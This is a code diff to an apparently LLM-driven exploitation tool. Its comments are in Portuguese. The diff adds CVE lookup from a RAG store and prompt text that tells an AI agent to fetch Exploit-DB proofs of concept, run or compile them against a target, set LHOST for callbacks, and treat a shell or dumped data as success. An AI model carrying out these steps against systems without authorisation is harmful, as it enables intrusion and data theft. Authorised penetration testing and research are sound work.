@@ -712,6 +712,17 @@ class AttackEngine(PipelineBase):
         if sploit_context:
             print(f"{C_CYAN}--- [SEARCHSPLOIT] PoCs do Exploit-DB para '{_terms}' ---{C_RESET}")
             print(f"{C_CYAN}{sploit_context}{C_RESET}")
+        # CVEs especificos desta versao (feed NVD/CIRCL ja ingerido no RAG) ->
+        # o LLM mira um CVE concreto via PoC, em vez de improvisar. Sem chamada
+        # de LLM extra: so recuperacao do RAG (escala pelo feed, nao por cards).
+        cve_context = ""
+        if self.use_rag and self.rag:
+            try:
+                _cd = self.rag.query(
+                    f"CVE vulnerabilities and public exploits for {_terms} port {port}", k=5)
+                cve_context = "\n\n".join(x.page_content for x in _cd[:5])
+            except Exception:
+                pass
         workdir = f"/tmp/ragsploit_work/{self.target_ip}_{port}"
         try:
             os.makedirs(workdir, exist_ok=True)
@@ -740,6 +751,22 @@ shells (nc + native clients available; pick the one matching the SERVICE BANNER:
 
 EXPLOIT-DB CANDIDATES (standalone PoCs; `searchsploit -m <EDB-ID>` copies one into the cwd, then run it with python3/perl/ruby/bash pointed at {self.target_ip}:{port}):
 {sploit_context}
+
+KNOWN CVEs FOR THIS EXACT VERSION (from the CVE feed in the RAG; prefer targeting a
+specific CVE that matches the banner, via a searchsploit PoC or a native client):
+{cve_context}
+
+HOW TO USE A PoC (this is how we cover CVEs that have NO Metasploit module - scales
+via the Exploit-DB corpus, not via hand-written recipes):
+1) searchsploit -m <EDB-ID>  copies the PoC file into the current working dir.
+2) head -40 <file>  to READ its usage/required args BEFORE running (never run blind).
+3) run it with the matching interpreter (python3/ruby/perl/bash; for .c use
+   'gcc file.c -o x && ./x'), pointed at {self.target_ip}:{port}, and set
+   LHOST={self.attacker_ip} if the PoC needs a callback.
+4) if it errors (missing arg, python2 idiom, lib), READ the traceback and fix the
+   command; do not install anything. Try the next candidate/CVE if a PoC is dead.
+5) SUCCESS = PROOF in the output (a shell, uid=, dumped rows/file contents, a
+   written artifact). A printed version/banner is NOT proof.
 
 COMMANDS ALREADY RUN AND THEIR OUTPUT:
 {hist_txt}
